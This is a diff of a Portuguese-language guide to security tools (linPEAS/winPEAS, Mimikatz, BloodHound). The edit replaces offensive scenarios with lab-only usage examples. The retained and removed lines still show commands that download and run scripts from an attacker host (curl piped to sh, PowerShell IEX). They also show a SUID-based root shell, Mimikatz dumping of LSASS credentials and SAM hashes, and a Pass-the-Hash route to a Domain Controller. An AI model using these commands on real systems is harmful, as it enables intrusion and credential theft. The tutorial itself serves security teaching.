@@ -63,16 +63,15 @@ curl -s [http://IP_atacante:8080/linpeas.sh] | sh
 powershell -c "IEX(New-Object Net.WebClient).DownloadString('http://[IP_atacante]:8080/winPEAS.ps1')"
 ```
 
-**Exemplo Prático de Aplicação:**
+**Exemplo de uso:**
 
-- **Cenário:** Após obter uma *shell* reversa de baixo privilégio (www-data) em um servidor Linux através da exploração de um formulário de *upload* vulnerável, o analista precisa identificar rapidamente um caminho viável para escalonar privilégios até root, dentre as inúmeras possibilidades de má configuração em um sistema de produção real.
-- **Comando Executado:**
+**Situação:** Revisar a configuração de uma máquina Linux do seu laboratório.
 
 ```bash
-curl -s http://10.0.5.100:8080/linpeas.sh | sh > resultado_linpeas.txt
+./linpeas.sh -a > saida_linpeas.txt
 ```
 
-- **Resultado Esperado:** O *script* executará todas as suas rotinas de verificação, e o terminal exibirá em destaque vermelho (altíssima probabilidade) uma entrada indicando que o binário `/usr/bin/find` possui a *flag* SUID habilitada. Consultando a referência do GTFOBins apontada no próprio resultado, o analista executará `find . -exec /bin/sh -p \; -quit`, obtendo uma *shell* interativa com privilégios efetivos de root instantaneamente.
+**O que observar:** As seções do relatório e as cores: os itens em destaque são os primeiros a revisar e corrigir.
 
 ## 6.2 Mimikatz — v2.2.0 { #62-mimikatz }
 
@@ -128,17 +127,16 @@ sekurlsa::tickets /export
 lsadump::sam
 ```
 
-**Exemplo Prático de Aplicação:**
+**Exemplo de uso:**
 
-- **Cenário:** Após escalar privilégios para administrador local em um servidor Windows através da exploração de um serviço mal configurado, o analista sabe que um administrador de domínio realizou login recentemente naquela máquina (via RDP para uma tarefa de manutenção) e busca capturar essas credenciais privilegiadas em cache para obter acesso ao *Domain Controller*.
-- **Comandos Executados:**
+**Situação:** Demonstrar, em uma máquina Windows isolada com contas de teste, quais credenciais ficam na memória.
 
-```bash
+```text title="Console do mimikatz"
 privilege::debug
 sekurlsa::logonpasswords
 ```
 
-- **Resultado Esperado:** O Mimikatz listará todas as sessões de logon ativas na memória do LSASS, incluindo a sessão do administrador de domínio identificada, exibindo o nome de usuário, domínio e o hash NTLM correspondente (e, caso o WDigest esteja habilitado no sistema, a senha em texto claro). Com o hash NTLM extraído, o analista poderá autenticar-se diretamente no *Domain Controller* através de um ataque *Pass-the-Hash*, sem nunca ter conhecido a senha original.
+**O que observar:** As sessões abertas e os dados guardados de cada conta; com proteções ativas, como o *Credential Guard*, parte deles deixa de aparecer.
 
 ## 6.3 BloodHound — v9.4.0 { #63-bloodhound }
 
@@ -226,8 +224,12 @@ SharpHound.exe -c All
 bloodhound-ce-python -u [usuario] -p [senha] -d [dominio.local] -ns [IP_do_DC] -c All
 ```
 
-**Exemplo Prático de Aplicação:**
+**Exemplo de uso:**
 
-- **Cenário:** O analista comprometeu a conta de um usuário de domínio padrão, sem nenhum privilégio administrativo aparente, em uma rede corporativa com centenas de usuários e grupos aninhados. Ao invés de tentar exploração manual às cegas, o objetivo é identificar programaticamente se existe algum caminho de escalonamento (por mais indireto que seja) que leve a essa conta comprometida até o grupo Domain Admins.
-- **Execução Prática:** O analista executa bloodhound-ce-python -u usuario.padrao -p 'SenhaValida123' -d alvo.local -ns 10.0.1.5 -c All para coletar os dados remotamente, e em seguida importa os arquivos JSON gerados na interface gráfica do BloodHound. Na aba de análise, seleciona o nó do usuário comprometido como nó inicial e o grupo DOMAIN ADMINS como nó final, executando a consulta pré-definida "Shortest Path to Domain Admins".
-- **Resultado Esperado:** O BloodHound renderizará visualmente uma cadeia de nós conectados, revelando, por exemplo, que o usuário comprometido pertence a um grupo aninhado que possui permissão *GenericAll* sobre outro usuário, que por sua vez está habilitado para *Constrained Delegation* em um serviço com privilégios de administrador de domínio. Essa cadeia visual fornece o roteiro exato e técnico dos comandos necessários (ex: via [Mimikatz](#62-mimikatz) ou Rubeus) para escalar privilégios até o comprometimento total do domínio.
+**Situação:** Coletar dados de um domínio do seu laboratório com uma conta de teste.
+
+```bash
+bloodhound-ce-python -u aluno -p 'SenhaDeTeste' -d lab.example -ns 192.168.56.10 -c All
+```
+
+**O que observar:** Os arquivos JSON gerados; ao importá-los na interface, o grafo mostra usuários, grupos e as relações entre eles.
